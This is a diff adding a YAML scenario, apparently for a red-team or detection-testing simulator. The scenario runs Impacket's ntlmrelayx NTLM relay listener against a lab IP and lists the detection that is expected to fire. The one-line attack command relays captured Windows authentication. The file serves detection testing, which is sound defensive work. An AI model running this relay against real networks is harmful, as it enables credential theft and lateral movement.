@@ -1,0 +1,16 @@
+# Extended coverage scenario — edit creds/target to your lab, then Fire.
+# Drives an established tool; runs only against REDSIM_LAB_SCOPES.
+id: ext-ntlm-relay
+name: NTLM relay listener (Impacket)
+technique: T1557
+generator: external_tool
+target: 192.168.20.30
+description: Impacket ntlmrelayx relay listener (needs a victim auth trigger).
+params:
+  command: "ntlmrelayx.py -t smb://{target} -smb2support"
+  label: impacket
+  max_seconds: 120
+expected_detections: ["Credential Access via NTLM Relay"]
+dwell_seconds: 90
+complexity: complex
+tags: [extended]
